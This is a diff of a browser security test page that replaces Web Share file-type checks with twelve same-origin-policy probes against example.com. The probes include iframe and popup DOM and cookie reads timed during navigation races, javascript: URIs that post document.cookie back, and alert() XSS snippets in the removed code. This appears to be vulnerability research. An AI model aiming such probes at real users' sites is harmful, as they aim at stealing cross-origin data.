@@ -3,98 +3,114 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Web Share API File Restriction Test</title>
+    <title>UXSS Origin Isolation Test</title>
     <style>
         body { font-family: monospace; background: #0a0a0a; color: #0f0; padding: 16px; }
         button { background: #1a1a1a; color: #0f0; border: 1px solid #0f0; padding: 10px 16px; font-family: monospace; cursor: pointer; border-radius: 4px; margin: 4px; }
         button:active { background: #0f0; color: #000; }
         .s { background: #111; border: 1px solid #333; border-radius: 6px; padding: 12px; margin: 10px auto; max-width: 650px; text-align: left; }
         .s h3 { color: #0ff; font-size: 0.85em; margin: 0 0 4px; }
-        .s p { color: #666; font-size: 0.72em; margin: 0 0 8px; }
+        .s p { color: #666; font-size: 0.72em; margin: 0 0 8px; line-height: 1.4; }
         #log { background: #000; border: 1px solid #333; border-radius: 4px; padding: 10px; margin: 16px auto; max-width: 650px; max-height: 400px; overflow-y: auto; font-size: 0.72em; white-space: pre-wrap; text-align: left; }
         .c { color: #0ff; } .y { color: #ff0; } .r { color: #f44; } .g { color: #0f0; }
+        iframe { border: 1px solid #333; display: block; margin: 8px 0; }
     </style>
 </head>
 <body>
 
-<h2 style="color:#0ff;">Web Share API — File Type Restriction Test</h2>
-<p style="color:#666;font-size:0.75em;">Tests whether navigator.share() enforces file type restrictions. All files contain benign plaintext.</p>
+<h2 style="color:#0ff;">UXSS Origin Isolation Test</h2>
+<p style="color:#666;font-size:0.75em;">
+    Tests whether browser enforces Same-Origin Policy between different origins.<br>
+    Origin A (this page) tries to access DOM/data of Origin B (cross-origin iframe/popup).<br>
+    Host this on artha231.github.io — Origin B uses example.com as a safe cross-origin target.
+</p>
 
 <div class="s">
-    <h3>T1: Share .txt (should work)</h3>
-    <p>Baseline — sharing a plain text file. Expected: success.</p>
-    <button onclick="t1()">Share</button>
+    <h3>T1: Direct DOM Access on Cross-Origin Iframe</h3>
+    <p>Loads example.com in iframe, tries to read its document.title and document.cookie.</p>
+    <button onclick="t1()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T2: Share .html as text/plain</h3>
-    <p>MIME says text/plain but extension is .html. Does the browser trust MIME or extension?</p>
-    <button onclick="t2()">Share</button>
+    <h3>T2: about:blank Iframe → Navigate → Read DOM Race</h3>
+    <p>Creates about:blank iframe (same-origin), writes to it, navigates it cross-origin,
+       then tries to read DOM during transition. UXSS if readable after navigation.</p>
+    <button onclick="t2()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T3: Share .apk (application/vnd.android.package-archive)</h3>
-    <p>Executable file type. Should the browser block sharing APKs?</p>
-    <button onclick="t3()">Share</button>
+    <h3>T3: Popup window.open + DOM Read Race</h3>
+    <p>Opens popup to about:blank (inherits origin), navigates to example.com,
+       tries to read popup DOM at various timings during navigation.</p>
+    <button onclick="t3()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T4: Share .apk as application/octet-stream</h3>
-    <p>APK extension but generic MIME. Does the browser still flag it?</p>
-    <button onclick="t4()">Share</button>
+    <h3>T4: javascript: URI on Cross-Origin Iframe</h3>
+    <p>Tries to run javascript: URI on a cross-origin iframe. Should be blocked by SOP.</p>
+    <button onclick="t4()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T5: Share .exe (application/x-msdownload)</h3>
-    <p>Windows executable via share on Android. Blocked or allowed?</p>
-    <button onclick="t5()">Share</button>
+    <h3>T5: Blob URL Iframe → Navigate Cross-Origin → DOM Access</h3>
+    <p>Creates blob: iframe (same-origin context), navigates it cross-origin,
+       tries DOM access during the transition window.</p>
+    <button onclick="t5()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T6: Share .html with script (text/html)</h3>
-    <p>HTML file containing JavaScript. If shared to a browser/webview, it could execute.</p>
-    <button onclick="t6()">Share</button>
+    <h3>T6: document.domain Relaxation</h3>
+    <p>Sets document.domain to parent domain, checks if cross-origin iframe
+       with same TLD becomes accessible. Legacy API — should be restricted.</p>
+    <button onclick="t6()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T7: Share double extension .txt.apk</h3>
-    <p>Looks like .txt but final extension is .apk. Does share UI show real type?</p>
-    <button onclick="t7()">Share</button>
+    <h3>T7: postMessage Origin Validation</h3>
+    <p>Sends postMessage to cross-origin iframe. Checks if the iframe receives it
+       with the correct origin, and whether reply can leak data.</p>
+    <button onclick="t7()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T8: Share .svg with embedded script</h3>
-    <p>SVG files can contain JavaScript. Does the browser sanitize or warn?</p>
-    <button onclick="t8()">Share</button>
+    <h3>T8: iframe srcdoc → location.replace Cross-Origin</h3>
+    <p>Creates srcdoc iframe (same-origin), immediately replaces location to cross-origin.
+       Tries DOM access during the srcdoc→cross-origin transition.</p>
+    <button onclick="t8()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T9: Share multiple mixed files at once</h3>
-    <p>Shares .txt + .html + .apk together. Does the browser filter the dangerous ones?</p>
-    <button onclick="t9()">Share</button>
+    <h3>T9: History Back + DOM Read Race</h3>
+    <p>Iframe loads same-origin page, navigates cross-origin, calls history.back(),
+       tries to read DOM as it transitions back. Tests SOP enforcement during back-nav.</p>
+    <button onclick="t9()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T10: Share with MIME mismatch (image/png but .html)</h3>
-    <p>MIME says PNG image but content and extension are HTML. Which does the receiver trust?</p>
-    <button onclick="t10()">Share</button>
+    <h3>T10: Service Worker Fetch Intercept Cross-Origin</h3>
+    <p>Checks if a Service Worker can intercept and read a cross-origin fetch response
+       that wasn't served with CORS headers.</p>
+    <button onclick="t10()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T11: canShare() vs share() discrepancy</h3>
-    <p>Checks if canShare() returns true for files that share() actually rejects. A mismatch is a spec bug.</p>
-    <button onclick="t11()">Run All Checks</button>
+    <h3>T11: window.open Name Channel Leak</h3>
+    <p>Opens popup with a window.name, navigates cross-origin, then back.
+       Tests if window.name persists across origins (known info leak vector).</p>
+    <button onclick="t11()">Run</button>
 </div>
 
 <div class="s">
-    <h3>T12: Share without user gesture (3s delay)</h3>
-    <p>Calls share() after a timeout — no direct click. Should be blocked.</p>
-    <button onclick="t12()">Arm (3s)</button>
+    <h3>T12: Cross-Origin CSS Property Read (CSS Exfil)</h3>
+    <p>Loads cross-origin page in iframe, tries getComputedStyle on its elements.
+       Should be blocked, but historically has had bypasses.</p>
+    <button onclick="t12()">Run</button>
 </div>
 
 <div style="margin-top:12px;">
     <button onclick="logEl.innerHTML=''">Clear</button>
     <button onclick="navigator.clipboard.writeText(logEl.textContent).then(()=>L('Copied.','g'))">Copy</button>
+    <button onclick="runAll()">Run All</button>
 </div>
 <div id="log"></div>
 
@@ -102,135 +118,293 @@
 const logEl = document.getElementById('log');
 function L(m,c){const d=document.createElement('div');if(c)d.className=c;d.textContent='['+new Date().toISOString().substr(11,12)+'] '+m;logEl.appendChild(d);logEl.scrollTop=logEl.scrollHeight;}
 
-const BENIGN = 'This is a benign test file for Web Share API research.';
+const CROSS = 'https://example.com';
+const THIS_ORIGIN = location.origin;
 
-function mkFile(name, content, mime) {
-    return new File([content || BENIGN], name, { type: mime || 'text/plain' });
+function mkIframe(src, visible) {
+    const f = document.createElement('iframe');
+    if (visible) { f.style.cssText = 'width:300px;height:80px;'; }
+    else { f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;'; }
+    if (src) f.src = src;
+    document.body.insertBefore(f, logEl);
+    setTimeout(() => { try{f.remove()}catch(e){} }, 12000);
+    return f;
 }
 
-async function tryShare(label, files, extraData) {
-    L('=== ' + label + ' ===', 'c');
+function tryReadDOM(target, label) {
+    const reads = {};
+    try { reads.title = target.document.title; } catch(e) { reads.title = 'BLOCKED:'+e.name; }
+    try { reads.cookie = target.document.cookie; } catch(e) { reads.cookie = 'BLOCKED:'+e.name; }
+    try { reads.body = target.document.body.innerHTML.slice(0,80); } catch(e) { reads.body = 'BLOCKED:'+e.name; }
+    try { reads.href = target.location.href; } catch(e) { reads.href = 'BLOCKED:'+e.name; }
 
-    if (!navigator.share) { L('Web Share API not supported.', 'r'); return; }
-    if (!navigator.canShare) { L('canShare() not supported.', 'y'); }
+    const leaked = Object.values(reads).some(v => !String(v).startsWith('BLOCKED'));
+    L(`[${label}] title:${reads.title}`, leaked?'r':'g');
+    L(`[${label}] cookie:${reads.cookie}`, leaked?'r':'g');
+    L(`[${label}] body:${reads.body}`, leaked?'r':'g');
+    L(`[${label}] href:${reads.href}`, leaked?'r':'g');
+    if (leaked) L('⚠ UXSS — Cross-origin DOM readable!','r');
+    else L('✓ SOP enforced — DOM blocked.','g');
+    return leaked;
+}
 
-    const data = { files: files, ...(extraData || {}) };
+// T1: direct cross-origin iframe DOM read
+function t1() {
+    L('=== T1: Direct DOM access on cross-origin iframe ===','c');
+    const f = mkIframe(CROSS, true);
+    f.onload = () => { tryReadDOM(f.contentWindow, 'T1'); };
+    setTimeout(() => tryReadDOM(f.contentWindow, 'T1-retry'), 3000);
+}
 
-    // canShare check
-    if (navigator.canShare) {
-        const can = navigator.canShare(data);
-        L('canShare(): ' + can, can ? 'y' : 'g');
-    }
-
-    // share attempt
+// T2: about:blank → navigate → read race
+function t2() {
+    L('=== T2: about:blank → cross-origin nav → DOM read race ===','c');
+    const f = mkIframe('about:blank');
+    // write while same-origin
     try {
-        await navigator.share(data);
-        L('share(): SUCCESS — file was shared!', 'r');
-        L('CHECK: What did the receiving app get? Was type preserved?', 'y');
-    } catch(e) {
-        if (e.name === 'AbortError') {
-            L('share(): User cancelled (share dialog appeared).', 'y');
-            L('NOTE: Dialog appeared = browser ALLOWED this file type.', 'y');
-        } else if (e.name === 'NotAllowedError') {
-            L('share(): BLOCKED — NotAllowedError: ' + e.message, 'g');
-        } else if (e.name === 'TypeError') {
-            L('share(): BLOCKED — TypeError: ' + e.message, 'g');
-        } else {
-            L('share(): ERROR — ' + e.name + ': ' + e.message, 'y');
-        }
-    }
+        f.contentDocument.write('<html><body id="test">same-origin-content</body></html>');
+        L('Wrote to about:blank (same-origin): OK','c');
+    } catch(e) { L('Write failed: '+e.message,'r'); }
+
+    // read before nav
+    tryReadDOM(f.contentWindow, 'T2-before');
+
+    // navigate cross-origin
+    f.src = CROSS;
+
+    // try reading at various points during navigation
+    tryReadDOM(f.contentWindow, 'T2-immediate');
+    queueMicrotask(() => tryReadDOM(f.contentWindow, 'T2-microtask'));
+    requestAnimationFrame(() => tryReadDOM(f.contentWindow, 'T2-raf'));
+    setTimeout(() => tryReadDOM(f.contentWindow, 'T2-10ms'), 10);
+    setTimeout(() => tryReadDOM(f.contentWindow, 'T2-100ms'), 100);
+    setTimeout(() => tryReadDOM(f.contentWindow, 'T2-1s'), 1000);
 }
 
-// T1: baseline .txt
-function t1() { tryShare('T1: .txt (baseline)', [mkFile('test.txt')]); }
+// T3: popup DOM read race
+function t3() {
+    L('=== T3: Popup about:blank → cross-origin → DOM read race ===','c');
+    const w = window.open('about:blank');
+    if (!w) { L('Popup blocked.','r'); return; }
 
-// T2: .html as text/plain
-function t2() { tryShare('T2: .html as text/plain', [mkFile('page.html', '<h1>test</h1>', 'text/plain')]); }
+    w.document.write('<html><body>opener-content</body></html>');
+    tryReadDOM(w, 'T3-about:blank');
 
-// T3: .apk correct MIME
-function t3() { tryShare('T3: .apk (correct MIME)', [mkFile('app.apk', BENIGN, 'application/vnd.android.package-archive')]); }
+    w.location.href = CROSS;
 
-// T4: .apk as octet-stream
-function t4() { tryShare('T4: .apk (octet-stream)', [mkFile('app.apk', BENIGN, 'application/octet-stream')]); }
+    tryReadDOM(w, 'T3-immediate');
+    queueMicrotask(() => tryReadDOM(w, 'T3-microtask'));
+    setTimeout(() => tryReadDOM(w, 'T3-50ms'), 50);
+    setTimeout(() => tryReadDOM(w, 'T3-500ms'), 500);
+    setTimeout(() => { tryReadDOM(w, 'T3-2s'); w.close(); }, 2000);
+}
 
-// T5: .exe
-function t5() { tryShare('T5: .exe', [mkFile('setup.exe', BENIGN, 'application/x-msdownload')]); }
+// T4: javascript: URI on cross-origin iframe
+function t4() {
+    L('=== T4: javascript: URI on cross-origin iframe ===','c');
+    const f = mkIframe(CROSS);
+    f.onload = () => {
+        try {
+            f.src = 'javascript:parent.postMessage(document.cookie,"*")';
+            L('javascript: URI set on cross-origin iframe','y');
+        } catch(e) { L('javascript: URI blocked: '+e.message,'g'); }
 
-// T6: .html with script
+        try {
+            f.contentWindow.location = 'javascript:void(parent.postMessage(document.domain,"*"))';
+            L('javascript: via contentWindow.location set','y');
+        } catch(e) { L('javascript: via location blocked: '+e.message,'g'); }
+    };
+
+    window.addEventListener('message', function h(e) {
+        if (e.origin === THIS_ORIGIN) return;
+        L('⚠ UXSS — javascript: URI executed in cross-origin context! Data: '+e.data,'r');
+        window.removeEventListener('message',h);
+    });
+    setTimeout(() => L('T4: No cross-origin message received (correct).','g'), 3000);
+}
+
+// T5: blob iframe → navigate → DOM
+function t5() {
+    L('=== T5: blob: iframe → cross-origin nav → DOM race ===','c');
+    const html = '<html><body id="b">blob-content</body></html>';
+    const b = new Blob([html],{type:'text/html'});
+    const u = URL.createObjectURL(b);
+    const f = mkIframe(u);
+
+    f.onload = () => {
+        tryReadDOM(f.contentWindow, 'T5-blob');
+        f.src = CROSS;
+        tryReadDOM(f.contentWindow, 'T5-immediate');
+        queueMicrotask(() => tryReadDOM(f.contentWindow, 'T5-microtask'));
+        setTimeout(() => tryReadDOM(f.contentWindow, 'T5-100ms'), 100);
+        setTimeout(() => tryReadDOM(f.contentWindow, 'T5-1s'), 1000);
+    };
+}
+
+// T6: document.domain
 function t6() {
-    const html = '<html><body><script>alert("XSS via share")<\/script></body></html>';
-    tryShare('T6: .html with script', [mkFile('page.html', html, 'text/html')]);
-}
-
-// T7: double extension
-function t7() { tryShare('T7: .txt.apk', [mkFile('readme.txt.apk', BENIGN, 'application/vnd.android.package-archive')]); }
-
-// T8: SVG with script
-function t8() {
-    const svg = '<svg xmlns="http://www.w3.org/2000/svg"><script>alert("XSS")</script><text y="20">test</text></svg>';
-    tryShare('T8: .svg with script', [mkFile('image.svg', svg, 'image/svg+xml')]);
-}
-
-// T9: multiple mixed files
-function t9() {
-    tryShare('T9: mixed files (.txt + .html + .apk)', [
-        mkFile('notes.txt'),
-        mkFile('page.html', '<h1>test</h1>', 'text/html'),
-        mkFile('app.apk', BENIGN, 'application/vnd.android.package-archive')
-    ]);
-}
-
-// T10: MIME mismatch image/png but .html
-function t10() {
-    tryShare('T10: .html as image/png', [mkFile('photo.html', '<script>alert(1)</script>', 'image/png')]);
-}
-
-// T11: canShare vs share discrepancy
-async function t11() {
-    L('=== T11: canShare() vs share() comparison ===', 'c');
-    if (!navigator.canShare) { L('canShare() not available.', 'r'); return; }
-
-    const cases = [
-        { name: '.apk', file: mkFile('x.apk', BENIGN, 'application/vnd.android.package-archive') },
-        { name: '.exe', file: mkFile('x.exe', BENIGN, 'application/x-msdownload') },
-        { name: '.html+script', file: mkFile('x.html', '<script>alert(1)</script>', 'text/html') },
-        { name: '.svg+script', file: mkFile('x.svg', '<svg><script>alert(1)</script></svg>', 'image/svg+xml') },
-        { name: '.txt.apk', file: mkFile('x.txt.apk', BENIGN, 'application/vnd.android.package-archive') },
-        { name: '.apk as text/plain', file: mkFile('x.apk', BENIGN, 'text/plain') },
-    ];
-
-    for (const c of cases) {
-        const data = { files: [c.file] };
-        const can = navigator.canShare(data);
-        let shared = null;
-        try {
-            await navigator.share(data);
-            shared = 'success';
-        } catch(e) {
-            shared = e.name === 'AbortError' ? 'dialog-shown' : 'blocked';
-        }
-
-        const mismatch = can && shared === 'blocked';
-        L(`${c.name}: canShare=${can} share=${shared}${mismatch ? ' ⚠ MISMATCH' : ''}`, mismatch ? 'r' : 'g');
+    L('=== T6: document.domain relaxation ===','c');
+    L('Current origin: '+THIS_ORIGIN,'c');
+    try {
+        const parts = location.hostname.split('.');
+        const parent = parts.slice(-2).join('.');
+        document.domain = parent;
+        L('document.domain set to: '+document.domain,'y');
+    } catch(e) {
+        L('document.domain blocked: '+e.message,'g');
+        L('(Expected in modern browsers — feature is deprecated)','g');
     }
 }
 
-// T12: share without gesture
-function t12() {
-    L('T12: armed — share in 3s without gesture...', 'y');
-    setTimeout(async () => {
+// T7: postMessage origin check
+function t7() {
+    L('=== T7: postMessage to cross-origin iframe ===','c');
+    const f = mkIframe(CROSS);
+    f.onload = () => {
+        f.contentWindow.postMessage('ping-from-'+THIS_ORIGIN, '*');
+        L('postMessage sent to cross-origin iframe','c');
+        L('CHECK: If iframe had a listener, would it validate origin?','y');
+    };
+
+    // also try targeted origin
+    setTimeout(() => {
         try {
-            await navigator.share({ files: [mkFile('no-gesture.txt')] });
-            L('T12: share() SUCCESS without gesture!', 'r');
-        } catch(e) {
-            L('T12: share() blocked without gesture: ' + e.name, 'g');
-        }
-    }, 3000);
+            f.contentWindow.postMessage('targeted', CROSS);
+            L('Targeted postMessage sent to '+CROSS,'c');
+        } catch(e) { L('Targeted postMessage failed: '+e.message,'r'); }
+    }, 1000);
 }
 
-L('Web Share File Restriction Test loaded.', 'c');
-L('UA: ' + navigator.userAgent, 'c');
-L('share: ' + !!navigator.share + ' | canShare: ' + !!navigator.canShare, 'c');
+// T8: srcdoc → location.replace cross-origin
+function t8() {
+    L('=== T8: srcdoc → location.replace race ===','c');
+    const f = document.createElement('iframe');
+    f.style.cssText = 'width:1px;height:1px;opacity:0;position:fixed;';
+    f.srcdoc = '<html><body id="srcdoc-body">srcdoc-content</body></html>';
+    document.body.insertBefore(f, logEl);
+
+    f.onload = () => {
+        tryReadDOM(f.contentWindow, 'T8-srcdoc');
+        try {
+            f.contentWindow.location.replace(CROSS);
+            L('location.replace to cross-origin fired','c');
+        } catch(e) { L('location.replace blocked: '+e.message,'g'); }
+
+        tryReadDOM(f.contentWindow, 'T8-immediate');
+        queueMicrotask(() => tryReadDOM(f.contentWindow, 'T8-microtask'));
+        setTimeout(() => tryReadDOM(f.contentWindow, 'T8-500ms'), 500);
+        setTimeout(() => tryReadDOM(f.contentWindow, 'T8-2s'), 2000);
+    };
+    setTimeout(() => f.remove(), 10000);
+}
+
+// T9: history.back DOM read race
+function t9() {
+    L('=== T9: history.back + DOM read race ===','c');
+    const f = mkIframe('about:blank');
+
+    let step = 0;
+    f.onload = () => {
+        step++;
+        if (step === 1) {
+            // about:blank loaded — navigate cross
+            f.src = CROSS;
+        } else if (step === 2) {
+            // cross-origin loaded — go back
+            L('Cross-origin loaded. Calling history.back()...','c');
+            f.contentWindow.history.back();
+            // race reads
+            tryReadDOM(f.contentWindow, 'T9-immediate');
+            queueMicrotask(() => tryReadDOM(f.contentWindow, 'T9-microtask'));
+            setTimeout(() => tryReadDOM(f.contentWindow, 'T9-100ms'), 100);
+        } else if (step === 3) {
+            L('Back navigation complete.','c');
+            tryReadDOM(f.contentWindow, 'T9-after-back');
+        }
+    };
+}
+
+// T10: SW cross-origin fetch
+function t10() {
+    L('=== T10: Cross-origin fetch without CORS ===','c');
+    fetch(CROSS, { mode: 'no-cors' }).then(r => {
+        L('no-cors fetch status: '+r.status+' type:'+r.type,'c');
+        return r.text().then(t => {
+            L('Response body readable: '+t.slice(0,80),'r');
+            L('⚠ Cross-origin response body leaked!','r');
+        }).catch(e => {
+            L('Response body blocked (opaque): '+e.message,'g');
+        });
+    }).catch(e => L('Fetch failed: '+e.message,'g'));
+
+    // also try with cors mode (should fail without server headers)
+    fetch(CROSS, { mode: 'cors' }).then(r => {
+        return r.text().then(t => {
+            L('CORS fetch body: '+t.slice(0,80),'r');
+        });
+    }).catch(e => L('CORS fetch correctly blocked: '+e.name,'g'));
+}
+
+// T11: window.name persistence
+function t11() {
+    L('=== T11: window.name cross-origin persistence ===','c');
+    const w = window.open('about:blank');
+    if (!w) { L('Popup blocked.','r'); return; }
+
+    w.name = 'SECRET_DATA_LEAK_TEST';
+    L('Set window.name on about:blank: '+w.name,'c');
+
+    w.location.href = CROSS;
+    setTimeout(() => {
+        try {
+            const name = w.name;
+            if (name === 'SECRET_DATA_LEAK_TEST') {
+                L('⚠ window.name persisted across origins: "'+name+'"','r');
+                L('Info leak — data set on origin A readable after nav to origin B','r');
+            } else {
+                L('window.name cleared on cross-origin nav: "'+name+'"','g');
+            }
+        } catch(e) {
+            L('window.name read blocked: '+e.message,'g');
+        }
+        w.close();
+    }, 2000);
+}
+
+// T12: cross-origin getComputedStyle
+function t12() {
+    L('=== T12: Cross-origin CSS property read ===','c');
+    const f = mkIframe(CROSS);
+    f.onload = () => {
+        try {
+            const el = f.contentDocument.body;
+            const style = f.contentWindow.getComputedStyle(el);
+            L('⚠ getComputedStyle on cross-origin: color='+style.color,'r');
+        } catch(e) {
+            L('getComputedStyle blocked: '+e.name,'g');
+        }
+
+        try {
+            const links = f.contentDocument.querySelectorAll('a');
+            L('⚠ querySelectorAll on cross-origin: '+links.length+' links found','r');
+        } catch(e) {
+            L('querySelectorAll blocked: '+e.name,'g');
+        }
+    };
+}
+
+// Run all
+async function runAll() {
+    L('═══ RUNNING ALL ═══','c');
+    const tests = [t1,t2,t4,t5,t6,t7,t8,t10,t12];
+    for (const t of tests) { t(); await new Promise(r=>setTimeout(r,1500)); }
+    L('Popup tests (T3,T9,T11) skipped in batch — run manually.','y');
+}
+
+L('UXSS Origin Isolation Test loaded.','c');
+L('Origin A (this page): '+THIS_ORIGIN,'c');
+L('Origin B (target): '+CROSS,'c');
+L('UA: '+navigator.userAgent,'c');
 </script>
 </body>
 </html>
